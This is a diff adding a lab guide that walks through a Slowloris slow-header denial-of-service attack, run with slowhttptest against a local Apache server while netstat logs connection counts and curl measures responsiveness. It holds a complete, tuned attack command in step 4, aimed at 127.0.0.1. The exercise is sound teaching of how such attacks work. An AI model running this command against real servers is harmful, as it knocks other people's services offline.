@@ -1,0 +1,111 @@
+==================================================================
+TASK 1: SLOWLORIS ATTACK + NETSTAT CONNECTION MONITORING
+Works on any Debian/Kali-based Linux VM with Apache installed
+==================================================================
+
+------------------------------------------------------------------
+0. REQUIREMENTS
+------------------------------------------------------------------
+    sudo apt update
+    sudo apt install -y apache2 slowhttptest curl net-tools
+
+(net-tools provides netstat; "ss" is the modern equivalent and
+already present on Kali — commands for both are given below.)
+
+------------------------------------------------------------------
+1. START AND VERIFY THE TARGET WEB SERVER
+------------------------------------------------------------------
+    sudo systemctl start apache2
+    sudo systemctl status apache2
+    curl -I http://127.0.0.1/
+
+Expect "active (running)" and "HTTP/1.1 200 OK".
+
+------------------------------------------------------------------
+2. BASELINE CONNECTION COUNT (before attack)
+------------------------------------------------------------------
+Record this first, for row 0 of your table.
+
+    netstat -ant | grep ':80'
+    # or, modern equivalent:
+    ss -ant | grep ':80'
+
+    # Just the count:
+    netstat -ant | grep ':80' | wc -l
+
+------------------------------------------------------------------
+3. START LIVE CONNECTION LOGGING (separate terminal, run BEFORE attack)
+------------------------------------------------------------------
+This logs the port-80 connection count every second to a file you
+can turn directly into your table.
+
+    while true; do
+        echo "$(date +%H:%M:%S) $(netstat -ant | grep ':80' | wc -l)"
+        sleep 1
+    done | tee netstat_log.txt
+
+Leave this running in its own terminal for the whole test.
+Press Ctrl+C to stop once the attack (step 4) finishes.
+
+------------------------------------------------------------------
+4. RUN THE SLOWLORIS ATTACK (separate terminal)
+------------------------------------------------------------------
+    slowhttptest -H -c 300 -r 10 -i 10 -t GET -p 3 -l 60 \
+        -u http://127.0.0.1/ -g -o slowloris_netstat_test
+
+Flags:
+    -H      slow-header (Slowloris) mode
+    -c 300  max 300 connections (push it higher than the earlier lab
+            so the connection climb is visible in netstat)
+    -r 10   10 new connections per second
+    -i 10   10-second follow-up interval
+    -t GET  HTTP method
+    -p 3    probe timeout
+    -l 60   60-second test duration
+    -u      target URL
+    -g -o   generate stats, output file prefix
+
+------------------------------------------------------------------
+5. CHECK SERVER RESPONSIVENESS DURING THE ATTACK (3rd terminal)
+------------------------------------------------------------------
+    while true; do
+        date
+        curl -s -o /dev/null -w 'HTTP %{http_code} | %{time_total}s\n' \
+            --max-time 3 http://127.0.0.1/
+        sleep 2
+    done
+
+Press Ctrl+C once the attack finishes. Compare response times/codes
+here against the connection counts in netstat_log.txt for the same
+timestamps — this is what shows "how it affects responsiveness."
+
+------------------------------------------------------------------
+6. BUILD YOUR TABLE FROM THE LOG
+------------------------------------------------------------------
+Open netstat_log.txt — each line is "HH:MM:SS  count". Pick rows at
+regular intervals (e.g. every 5-10 seconds) and lay them out like:
+
+    Time       Open Connections (port 80)   Server Response
+    00:00         (baseline count)               200 OK, fast
+    00:10         ...                             ...
+    00:20         ...                             ...
+    ...
+    00:60         (post-attack count)         200 OK (recovered)
+
+Pull the "Server Response" column from what step 5 printed at the
+matching timestamps.
+
+------------------------------------------------------------------
+7. POST-ATTACK VERIFICATION
+------------------------------------------------------------------
+    sudo systemctl status apache2
+    curl -I http://127.0.0.1/
+    netstat -ant | grep ':80' | wc -l
+    xdg-open slowloris_netstat_test.html
+
+Confirm Apache is still "active (running)" and the connection count
+has dropped back toward baseline.
+
+==================================================================
+END OF TASK 1 GUIDE
+==================================================================
